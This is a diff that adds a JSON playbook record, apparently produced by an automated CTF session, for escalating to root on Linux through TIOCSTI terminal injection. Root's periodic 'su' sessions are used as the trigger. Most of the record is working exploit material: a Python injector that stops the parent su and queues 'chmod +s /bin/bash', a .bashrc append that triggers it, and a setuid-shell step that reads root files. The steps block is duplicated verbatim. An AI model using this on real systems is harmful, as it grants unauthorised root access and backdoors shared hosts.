@@ -1,0 +1,409 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "linux-tty-pushback-su-cron-privesc",
+  "technique_id": "TECH-0BEFD653EA7AD597",
+  "name": "Linux TTY pushback via su and .bashrc",
+  "category": "misc",
+  "schema_category": "",
+  "subcategory": "privilege_escalation",
+  "platform": "Linux with a shared TTY (Ubuntu 20.04 and similar)",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Linux",
+    "PAM",
+    "su",
+    "TIOCSTI",
+    "bash"
+  ],
+  "description": "When a privileged process runs 'su - user' on a shared pseudo-terminal (for example a root cron job that opens an interactive shell to run a backup), the unprivileged user can inject keystrokes into that terminal with TIOCSTI. A payload in the user's .bashrc stops its parent su and queues 'chmod +s /bin/bash', which the root-side shell executes after su returns.",
+  "concept": "Escalate from a user that root periodically su's into, to a root shell via TTY pushback.",
+  "objective": "Escalate from a user that root periodically su's into, to a root shell via TTY pushback.",
+  "prerequisites": [],
+  "indicators": [
+    "periodic root process 'su - USER' on a pts",
+    "user .bashrc is writable",
+    "TIOCSTI available",
+    "root-owned shell shares the same TTY"
+  ],
+  "flag_method": {
+    "method": "Inject a privileged command into a root-owned TTY via a .bashrc trigger, then use the resulting SUID shell.",
+    "location": "/root after privilege escalation",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "A root process that su's into an unprivileged account on a shared TTY creates a pushback opportunity.",
+    "Stopping the parent su lets the root-side shell read the queued TIOCSTI characters.",
+    "TIOCSTI is restricted on newer kernels; this technique works on older Ubuntu hosts."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live on Backtrack: the root cron su - orville appeared every minute on pts/0; the .bashrc injector produced a SUID /bin/bash and /bin/bash -p read the root flag.",
+    "evidence": "Periodic root su process, SUID bit on /bin/bash, and euid=0. No live passwords or flags are stored here.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T19:09:47.402083+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live on Backtrack: the root cron su - orville appeared every minute on pts/0; the .bashrc injector produced a SUID /bin/bash and /bin/bash -p read the root flag. Periodic root su process, SUID bit on /bin/bash, and euid=0. No live passwords or flags are stored here.",
+  "when": {
+    "signals": [
+      "ps shows root 'su - user' on a pts every minute",
+      "unprivileged user owns the target account",
+      "no sudo rights"
+    ],
+    "services": [],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "spot",
+      "order": 1,
+      "phase": "recon",
+      "title": "Find the privileged su process and its TTY",
+      "action": "Watch processes for a root-owned su into your account and note the controlling terminal.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "for i in $(seq 1 90); do ps -eo pid,ppid,user,tty,args | grep 'su - USER' | grep -v grep; sleep 1; done",
+      "commands": [
+        {
+          "shell": "for i in $(seq 1 90); do ps -eo pid,ppid,user,tty,args | grep 'su - USER' | grep -v grep; sleep 1; done",
+          "description": "",
+          "expected": "A root 'su - USER' process on a pts such as pts/0, repeating on a schedule."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A root 'su - USER' process on a pts such as pts/0, repeating on a schedule.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use pspy64 to watch process events without root.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "injector",
+      "order": 2,
+      "phase": "setup",
+      "title": "Create the TIOCSTI injector",
+      "action": "The script stops its parent su so the root shell regains the terminal, then queues the SUID command one character at a time.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cat > /dev/shm/inj.py <<'EOF'\n#!/usr/bin/env python3\nimport fcntl, termios, os, signal\nos.kill(os.getppid(), signal.SIGSTOP)\nfor char in 'chmod +s /bin/bash\\n':\n    fcntl.ioctl(0, termios.TIOCSTI, char)\nEOF\nchmod +x /dev/shm/inj.py",
+      "commands": [
+        {
+          "shell": "cat > /dev/shm/inj.py <<'EOF'\n#!/usr/bin/env python3\nimport fcntl, termios, os, signal\nos.kill(os.getppid(), signal.SIGSTOP)\nfor char in 'chmod +s /bin/bash\\n':\n    fcntl.ioctl(0, termios.TIOCSTI, char)\nEOF\nchmod +x /dev/shm/inj.py",
+          "description": "",
+          "expected": "The injector exists and is executable."
+        }
+      ],
+      "code": "#!/usr/bin/env python3\nimport fcntl, termios, os, signal\nos.kill(os.getppid(), signal.SIGSTOP)\nfor char in 'chmod +s /bin/bash\\n':\n    fcntl.ioctl(0, termios.TIOCSTI, char)",
+      "language": "bash",
+      "tool": "",
+      "expected": "The injector exists and is executable.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Compile a small C equivalent with ioctl(fd, TIOCSTI, &c) if Python is unavailable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "bashrc",
+      "order": 3,
+      "phase": "exploit",
+      "title": "Trigger the injector on the next login shell",
+      "action": "Append the injector to the target user's .bashrc so it runs inside the next root-initiated su login.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "echo 'python3 /dev/shm/inj.py' >> /home/USER/.bashrc",
+      "commands": [
+        {
+          "shell": "echo 'python3 /dev/shm/inj.py' >> /home/USER/.bashrc",
+          "description": "",
+          "expected": "The next 'su - USER' executes the injector."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The next 'su - USER' executes the injector.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If .bashrc returns early for non-interactive shells, target .profile or a file sourced by the specific shell invocation.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "wait",
+      "order": 4,
+      "phase": "exploit",
+      "title": "Wait for the SUID bit",
+      "action": "Poll /bin/bash until the injected chmod runs on the root side.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "for i in $(seq 1 120); do [ -u /bin/bash ] && ls -l /bin/bash && break; sleep 1; done",
+      "commands": [
+        {
+          "shell": "for i in $(seq 1 120); do [ -u /bin/bash ] && ls -l /bin/bash && break; sleep 1; done",
+          "description": "",
+          "expected": "-rwsr-sr-x 1 root root /bin/bash"
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "-rwsr-sr-x 1 root root /bin/bash",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If nothing changes, verify the su process shares the same TTY and that TIOCSTI is permitted.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "root",
+      "order": 5,
+      "phase": "post",
+      "title": "Use the SUID bash",
+      "action": "Preserve the effective root UID with bash -p, then read the root flag.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "/bin/bash -p -c 'id; cat /root/flag3.txt'",
+      "commands": [
+        {
+          "shell": "/bin/bash -p -c 'id; cat /root/flag3.txt'",
+          "description": "",
+          "expected": "uid=... euid=0(root) and the root flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "uid=... euid=0(root) and the root flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Restore SELinux/AppArmor context or use another SUID target.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "spot",
+      "order": 1,
+      "phase": "recon",
+      "title": "Find the privileged su process and its TTY",
+      "action": "Watch processes for a root-owned su into your account and note the controlling terminal.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "for i in $(seq 1 90); do ps -eo pid,ppid,user,tty,args | grep 'su - USER' | grep -v grep; sleep 1; done",
+      "commands": [
+        {
+          "shell": "for i in $(seq 1 90); do ps -eo pid,ppid,user,tty,args | grep 'su - USER' | grep -v grep; sleep 1; done",
+          "description": "",
+          "expected": "A root 'su - USER' process on a pts such as pts/0, repeating on a schedule."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A root 'su - USER' process on a pts such as pts/0, repeating on a schedule.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use pspy64 to watch process events without root.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "injector",
+      "order": 2,
+      "phase": "setup",
+      "title": "Create the TIOCSTI injector",
+      "action": "The script stops its parent su so the root shell regains the terminal, then queues the SUID command one character at a time.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cat > /dev/shm/inj.py <<'EOF'\n#!/usr/bin/env python3\nimport fcntl, termios, os, signal\nos.kill(os.getppid(), signal.SIGSTOP)\nfor char in 'chmod +s /bin/bash\\n':\n    fcntl.ioctl(0, termios.TIOCSTI, char)\nEOF\nchmod +x /dev/shm/inj.py",
+      "commands": [
+        {
+          "shell": "cat > /dev/shm/inj.py <<'EOF'\n#!/usr/bin/env python3\nimport fcntl, termios, os, signal\nos.kill(os.getppid(), signal.SIGSTOP)\nfor char in 'chmod +s /bin/bash\\n':\n    fcntl.ioctl(0, termios.TIOCSTI, char)\nEOF\nchmod +x /dev/shm/inj.py",
+          "description": "",
+          "expected": "The injector exists and is executable."
+        }
+      ],
+      "code": "#!/usr/bin/env python3\nimport fcntl, termios, os, signal\nos.kill(os.getppid(), signal.SIGSTOP)\nfor char in 'chmod +s /bin/bash\\n':\n    fcntl.ioctl(0, termios.TIOCSTI, char)",
+      "language": "bash",
+      "tool": "",
+      "expected": "The injector exists and is executable.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Compile a small C equivalent with ioctl(fd, TIOCSTI, &c) if Python is unavailable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "bashrc",
+      "order": 3,
+      "phase": "exploit",
+      "title": "Trigger the injector on the next login shell",
+      "action": "Append the injector to the target user's .bashrc so it runs inside the next root-initiated su login.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "echo 'python3 /dev/shm/inj.py' >> /home/USER/.bashrc",
+      "commands": [
+        {
+          "shell": "echo 'python3 /dev/shm/inj.py' >> /home/USER/.bashrc",
+          "description": "",
+          "expected": "The next 'su - USER' executes the injector."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The next 'su - USER' executes the injector.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If .bashrc returns early for non-interactive shells, target .profile or a file sourced by the specific shell invocation.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "wait",
+      "order": 4,
+      "phase": "exploit",
+      "title": "Wait for the SUID bit",
+      "action": "Poll /bin/bash until the injected chmod runs on the root side.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "for i in $(seq 1 120); do [ -u /bin/bash ] && ls -l /bin/bash && break; sleep 1; done",
+      "commands": [
+        {
+          "shell": "for i in $(seq 1 120); do [ -u /bin/bash ] && ls -l /bin/bash && break; sleep 1; done",
+          "description": "",
+          "expected": "-rwsr-sr-x 1 root root /bin/bash"
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "-rwsr-sr-x 1 root root /bin/bash",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If nothing changes, verify the su process shares the same TTY and that TIOCSTI is permitted.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "root",
+      "order": 5,
+      "phase": "post",
+      "title": "Use the SUID bash",
+      "action": "Preserve the effective root UID with bash -p, then read the root flag.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "/bin/bash -p -c 'id; cat /root/flag3.txt'",
+      "commands": [
+        {
+          "shell": "/bin/bash -p -c 'id; cat /root/flag3.txt'",
+          "description": "",
+          "expected": "uid=... euid=0(root) and the root flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "uid=... euid=0(root) and the root flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Restore SELinux/AppArmor context or use another SUID target.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "ps",
+    "python3",
+    "bash"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T19:09:47.402665+00:00",
+  "updated_at": "2026-12-02T19:09:47.431368+00:00"
+}
